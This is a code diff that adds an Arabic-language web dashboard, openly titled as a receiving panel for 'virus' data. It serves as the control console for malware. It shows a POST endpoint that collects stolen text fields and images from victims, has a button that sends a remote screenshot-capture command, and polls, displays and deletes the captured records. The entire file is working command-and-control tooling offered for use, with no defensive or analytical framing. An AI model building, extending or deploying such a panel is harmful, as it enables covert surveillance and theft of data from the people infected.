@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>لوحة استقبال بيانات الفيروس - DIG</title>
+    <style>
+        body { font-family: system-ui, -apple-system, sans-serif; background: #f1f5f9; color: #1e293b; margin: 0; padding: 20px; }
+        .container { max-width: 1000px; margin: auto; }
+        .header-box { background: #0f172a; color: #fff; padding: 20px; border-radius: 10px; margin-bottom: 20px; }
+        .url-bar { display: flex; gap: 10px; margin-top: 10px; }
+        .url-bar input { flex: 1; padding: 10px; border-radius: 6px; border: none; font-family: monospace; font-size: 15px; direction: ltr; }
+        button { background: #2563eb; color: #fff; border: none; padding: 10px 16px; border-radius: 6px; cursor: pointer; font-weight: bold; transition: background 0.3s;}
+        button:hover { background: #1d4ed8; }
+        button.danger { background: #dc2626; }
+        button.capture { background: #10b981; } /* زر التقاط الشاشة */
+        .card { background: #fff; border-radius: 8px; padding: 16px; margin-bottom: 14px; box-shadow: 0 1px 3px rgba(0,0,0,0.1); display: flex; justify-content: space-between; gap: 20px; align-items: flex-start; }
+        .fields { flex: 1; }
+        .field-row { padding: 6px 0; border-bottom: 1px solid #e2e8f0; font-size: 14px; }
+        .field-key { font-weight: bold; color: #334155; margin-left: 8px; }
+        .time { font-size: 12px; color: #64748b; margin-bottom: 8px; }
+        img.preview { max-width: 180px; max-height: 180px; border-radius: 6px; border: 1px solid #cbd5e1; object-fit: cover; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header-box">
+            <h1>لوحة استقبال البيانات (DIG Receiver)</h1>
+            <div class="url-bar">
+                <input type="text" id="endpointUrl" placeholder="Endpoint URL">
+                <button onclick="copyUrl()">نسخ الرابط</button>
+            </div>
+            <p style="margin-top: 15px;"><strong>رابط استقبال البيانات (POST Endpoint):</strong> استخدم هذا الرابط لإرسال النصوص والصور (حقل الصورة باسم image).</p>
+        </div>
+
+        <button onclick="triggerScreenshotCapture()" class="capture" style="margin-bottom: 20px;">📸 تشغيل أمر التقاط الشاشة الآن</button>
+
+        <div id="recordsList">
+            <!-- البيانات ستظهر هنا -->
+            جاري تحميل البيانات...
+        </div>
+
+        <button onclick="clearData()" class="danger" style="margin-top: 20px;">🗑️ مسح الكل</button>
+    </div>
+
+    <script>
+        const endpoint = window.location.origin + '/api/receive';
+        document.getElementById('endpointUrl').value = endpoint;
+
+        function copyUrl() {
+            const input = document.getElementById('endpointUrl');
+            input.select();
+            navigator.clipboard.writeText(input.value).then(() => {
+                alert('تم نسخ الرابط: ' + input.value);
+            });
+        }
+
+        // الدالة الجديدة لتشغيل أمر التقاط الشاشة
+        async function triggerScreenshotCapture() {
+            const captureData = {
+                action: 'capture_screenshot', // الأمر الخاص الذي يفهمه السيرفر
+                timestamp: new Date().toISOString()
+            };
+
+            try {
+                const response = await fetch(endpoint, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(captureData)
+                });
+
+                if (response.ok) {
+                    alert('✅ تم إرسال أمر التقاط الشاشة بنجاح إلى السيرفر.');
+                } else {
+                    const errorBody = await response.text();
+                    alert(`❌ فشل إرسال أمر التقاط الشاشة. حالة الاستجابة: ${response.status} - التفاصيل: ${errorBody}`);
+                }
+            } catch (error) {
+                console.error('Error triggering capture:', error);
+                alert('🔥 حدث خطأ أثناء الاتصال بالسيرفر.');
+            }
+        }
+
+        async function loadData() {
+            try {
+                const res = await fetch('/api/data');
+                const data = await res.json();
+                const container = document.getElementById('recordsList');
+
+                if (!data || data.length === 0) {
+                    container.innerHTML = 'لا توجد بيانات مستلمة بعد.';
+                    return;
+                }
+
+                container.innerHTML = data.map(item => {
+                    const rows = Object.entries(item.fields || {}).map(([k, v]) =>
+                        `<div class="field-row">
+                            <span class="field-key">${k}:</span> 
+                            <span>${v}</span>
+                        </div>`
+                    ).join('');
+
+                    return `
+                        <div class="card">
+                            <div class="fields">
+                                <div class="time">🕒 وقت الاستلام: ${item.timestamp}</div>
+                                ${rows || '<p>بدون حقول نصية مفصلة</p>'}
+                            </div>
+                            ${item.imageUrl ? `<img src="${item.imageUrl}" class="preview" alt="صورة مستلمة">` : ''}
+                        </div>
+                    `;
+                }).join('');
+            } catch (error) {
+                document.getElementById('recordsList').innerHTML = `<p style="color: red;">حدث خطأ أثناء تحميل البيانات: ${error.message}</p>`;
+            }
+        }
+
+        async function clearData() {
+            if (confirm('⚠️ هل تريد مسح جميع السجلات من الخادم؟')) {
+                try {
+                    await fetch('/api/data', { method: 'DELETE' });
+                    loadData();
+                    alert('✅ تم مسح جميع السجلات.');
+                } catch (error) {
+                    alert('❌ فشل في مسح السجلات.');
+                }
+            }
+        }
+
+        loadData();
+        setInterval(loadData, 4000); // تحديث تلقائي كل 4 ثوانٍ
+    </script>
+</body>
+</html>
